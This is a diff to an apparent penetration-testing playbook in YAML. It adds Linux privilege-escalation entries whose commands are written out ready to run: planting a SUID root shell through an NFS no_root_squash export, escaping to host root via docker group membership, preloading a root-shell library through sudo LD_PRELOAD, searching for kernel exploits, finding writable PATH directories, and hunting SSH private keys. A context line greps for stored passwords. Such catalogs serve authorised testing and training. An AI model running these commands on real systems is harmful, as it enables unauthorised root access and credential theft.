@@ -102,3 +102,87 @@
   when: target.os == linux
   command: cat ~/.bash_history 2>/dev/null; grep -rinE "password|passwd|secret" /etc /home /var/www 2>/dev/null
   source: OffSec Pen-200/18. Linux Privilege Escalation.md
+
+- id: lin-kernel-version
+  category: privesc-linux
+  title: Kernel and release
+  description: Read the kernel and distro version to search for a matching local exploit.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == linux
+  command: uname -a; cat /etc/os-release; searchsploit linux kernel $(uname -r | cut -d- -f1)
+  source: searchsploit
+
+- id: lin-nfs-rootsquash
+  category: privesc-linux
+  title: NFS no_root_squash
+  description: An export with no_root_squash lets you plant a root-owned SUID shell from your box.
+  roles: [target, attacker]
+  inputs: { export: "/share" }
+  run_on: attacker
+  when: target.os == linux
+  steps:
+    - on: attacker
+      label: List exports
+      cmd: showmount -e {{target}}
+    - on: attacker
+      label: Mount and plant a SUID shell
+      cmd: mkdir -p /mnt/nfs && mount -o rw {{target}}:{{export}} /mnt/nfs && cp /bin/bash /mnt/nfs/rootsh && chmod +s /mnt/nfs/rootsh
+    - on: target
+      label: Run the SUID shell on the target
+      cmd: "{{export}}/rootsh -p"
+  source: nfs-common
+
+- id: lin-docker-group
+  category: privesc-linux
+  title: Docker group escape
+  description: A user in the docker group can mount the host filesystem as root in a container.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == linux
+  command: docker run -v /:/mnt --rm -it alpine chroot /mnt sh
+  source: docker
+
+- id: lin-sudo-ld-preload
+  category: privesc-linux
+  title: sudo LD_PRELOAD
+  description: When sudo keeps LD_PRELOAD, load a library that spawns a root shell.
+  roles: [target]
+  inputs: { binary: "apache2" }
+  run_on: target
+  when: target.os == linux
+  steps:
+    - on: target
+      label: Confirm env_keep includes LD_PRELOAD
+      cmd: sudo -l
+    - on: target
+      label: Build the library
+      cmd: gcc -fPIC -shared -o /tmp/pre.so pre.c -nostartfiles
+    - on: target
+      label: Run an allowed binary with it preloaded
+      cmd: sudo LD_PRELOAD=/tmp/pre.so {{binary}}
+  source: gcc
+
+- id: lin-path-hijack
+  category: privesc-linux
+  title: Writable PATH directories
+  description: Find writable directories on PATH, a candidate for hijacking a relative command.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == linux
+  command: echo $PATH; find / -writable -type d 2>/dev/null | grep -E '^(/usr|/bin|/sbin|/opt)'
+  source: find
+
+- id: lin-ssh-key-hunt
+  category: privesc-linux
+  title: Hunt SSH keys
+  description: Locate private keys and authorized_keys files to reuse or add access.
+  roles: [target]
+  inputs: {}
+  run_on: target
+  when: target.os == linux
+  command: find / \( -name id_rsa -o -name id_ed25519 -o -name authorized_keys \) 2>/dev/null
+  source: find
